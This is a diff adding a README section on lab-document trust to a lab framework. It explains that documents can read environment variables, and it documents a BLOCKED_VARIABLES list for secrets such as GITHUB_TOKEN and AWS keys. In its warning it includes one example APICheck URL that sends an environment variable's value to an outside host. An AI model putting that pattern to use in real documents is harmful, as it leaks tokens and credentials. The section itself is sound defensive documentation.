@@ -187,6 +187,31 @@ Use the following environment variable to point the framework at OpenShift:
 
 You will need to create your own `/.env` file to use remote MDX documents. Use the `/.env.example` as a template.
 
+### Lab document trust and blocked variables
+
+Treat lab documents like code. A document can read any variable the framework can see: environment variables, lab info and UDF metadata. It can do this through `${...}` placeholders in `APICheck` URLs and paths, `GetVariable`, and Docker `env` and `attrs`. Whoever can change the documents (the local `src/app/docs` folder or the remote repository) can therefore:
+
+1. Display a variable's value on the page.
+1. Send a variable's value to any host, for example ``url={`https://example.com/?v=${process.env["NAME"]}`}`` in an `APICheck`. The check request is made by the framework server.
+
+The browser can also call `/api/variables/resolve` directly to read any variable by name.
+
+This is expected when the lab author also controls the environment the lab runs in. If the framework's environment also holds secrets that lab authors should not see, such as platform tokens or cloud credentials, list them in `BLOCKED_VARIABLES`:
+
+```shell
+BLOCKED_VARIABLES="GITHUB_TOKEN,AWS_*,*_PASSWORD"
+```
+
+1. Names are separated by commas or spaces and compared without regard to case.
+1. `*` matches any characters, so `*_TOKEN` blocks every name ending in `_TOKEN`.
+1. A blocked variable reads as empty everywhere a document or the browser can reach it: placeholders, `GetVariable`, `/api/variables/resolve`, required-variable checks, and Docker `env` and `attrs`. It is never looked up in lab info or UDF metadata either.
+1. A blocked variable cannot be changed from the browser, for example with `SetVariable`.
+1. `BLOCKED_VARIABLES` itself is always blocked, so it cannot be read or cleared from a document or the browser.
+
+The framework reads its own settings the same way, so do not block them or the matching feature stops working: `REMOTE_DOCS_*`, `DOCKER_API_URL`, `CONTAINER_DOCKER_NETWORK`, `DEPLOYMENT_IDENTIFIER` and `SIMULATE_LOAD_DELAY`.
+
+Blocking limits what documents can reach. It does not make untrusted documents safe. The only complete protection is to keep secrets that lab authors must not see out of the framework's environment.
+
 ### Document Source
 
 The framework loads lab documents from either the local file system or a remote GitHub repository. A single environment variable, `REMOTE_DOCS_REPO_SERVER`, controls which source is used.
